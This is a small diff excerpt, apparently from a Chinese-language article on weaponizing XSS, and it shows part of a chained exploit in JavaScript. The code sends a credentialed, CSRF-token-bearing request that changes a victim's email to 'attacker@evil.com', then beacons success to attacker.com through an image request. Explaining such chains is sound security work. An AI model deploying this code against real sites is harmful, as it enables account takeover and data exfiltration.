@@ -32,7 +32,7 @@ MSRC（微软安全响应中心）2025年11月专题《Weaponizing XSS》指出�
     method: 'POST',
     credentials: 'include',
     headers: {'Content-Type': 'application/json', 'X-CSRF-Token': token},
-    body: JSON.stringify({email: '<EMAIL-REDACTED>'})
+    body: JSON.stringify({email: 'attacker@evil.com'})
   });
   // 3. 回传结果（证明链式利用成功）
   new Image().src = 'https://attacker.com/chain?ok=' + (res.ok ? 1 : 0);
